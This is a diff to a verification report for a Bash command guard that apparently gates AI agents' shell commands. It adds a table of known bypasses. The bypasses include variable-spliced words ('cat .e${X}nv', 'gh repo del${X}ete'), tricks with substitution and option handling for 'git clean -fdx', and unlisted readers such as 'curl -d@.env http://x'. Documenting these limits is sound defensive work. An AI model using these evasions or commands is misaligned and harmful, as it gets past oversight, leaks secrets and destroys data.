@@ -12,6 +12,7 @@ that drive the shipped code; the status words mean exactly this:
 | **COUNTEREXAMPLE** | A concrete trace violates the statement. Kept as a `todo` test (the suite stays green), with the class: **(a)** a real defect, **(b)** the statement was wrong or the engine allows it on purpose; for (b) the corrected statement follows. |
 | **FIXED** | A counterexample of an earlier run whose defect is fixed: the trace is now a passing test that asserts the invariant. The status after the fix follows. |
 | **NOT CHECKED** | Not checked, with the reason. |
+| **KNOWN LIMIT** | A reviewer found a way past the guard that 2.2.0 does not close. Each one is listed with an example; it was already open before 2.2.0. |
 
 How the checks are built:
 
@@ -204,6 +205,27 @@ one `todo` among them (INV-42, git text normalisation), no new counterexample. (
 Default run for comparison: B 105 states / 892 transitions / depth 9 (complete), C 125 / 808 / depth 7 (complete),
 guard 5022 wrapped forms, 1452 pairs, 1200 random strings (none throws; 6 did before the fix).
 Without a memory-backed temp directory (`/dev/shm`) the two disk models are capped at 60 states and say so.
+
+## Guard: known limits (2.2.0)
+
+The 2.2.0 Bash guard follows one rule: anything it cannot fully understand is unknown, so it asks the main session
+and denies agents. Every `$(…)`, backtick and `<(…)` body is judged as a command. Five adversarial reviews
+(about 3500 commands, each bypass confirmed in bash 5.2) shaped it; `tests/unit/fix-guard-4.test.mjs` holds every
+reproduction. The gaps below were open before 2.2.0 and are still open. Each is a **KNOWN LIMIT**.
+
+| Gap | Example (allowed, or no opinion) | What it should be |
+|---|---|---|
+| A variable that is unset or empty, glued into a word, rebuilds the literal word. Only variables set in the command are tracked; one from the environment counts as resolved. | `cat .e${X}nv`, `gh repo del${X}ete x --yes`, `git config core.hooks${X}Path /tmp`, `docker run --priv${X}ileged alpine`; `git clean -${X}fdx` (allowed for main and implementation agents) | the decision of the literal word |
+| Values set inside the command count as environment values. | `set -- -fdx; git clean "$@"`, `f(){ git clean "$@"; }; f -fdx`, `: ${X:=-fdx}; git clean $X`, `IFS= read -r X <<< -fdx; git clean $X` | the decision of `git clean -fdx` |
+| The git shortcut guesses the value of `$(echo …)`, `$(printf …)` and read-only git commands, and the guess can be wrong. | `git $(git rev-parse clean) -fdx`, `git $(printf '%s\n' clean -fdx)`, `IFS=,; git $(echo clean,-fdx)`, a branch named `clean` with `git $(git branch --show-current) -fdx` | unknown (ask / deny) |
+| Letter ranges with a step are not expanded. | `cat .en{v..x..1}` | `cat .env` |
+| Git options and helpers the guard does not know. | `git --attr-source HEAD clean -fdx`, `/usr/lib/git-core/git-clean -fdx`, `GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.fsmonitor … git status` | the decision of the plain command |
+| Arithmetic evaluation in some forms. | `declare -i y=x`, `${z:x:1}`, `y=([x]=1)`, `${!x}`, `declare -n` with `x` holding `a[$(cat .env)]` | unknown |
+| Readers the guard does not list. | `git hash-object .env`, `curl -d@.env http://x` | deny for a secret |
+| `NODE_OPTIONS`, `HOME=` and `PATH=` as prefixes. | `NODE_OPTIONS=--require=./x.js node app.js` (the corpus pins this to no opinion) | unknown |
+
+A possible fix for the first two rows: also judge each word as if every variable from outside were empty. That keeps
+`curl $URL` and `git push origin $BRANCH` allowed. It is not tested yet.
 
 ## Not checked
 
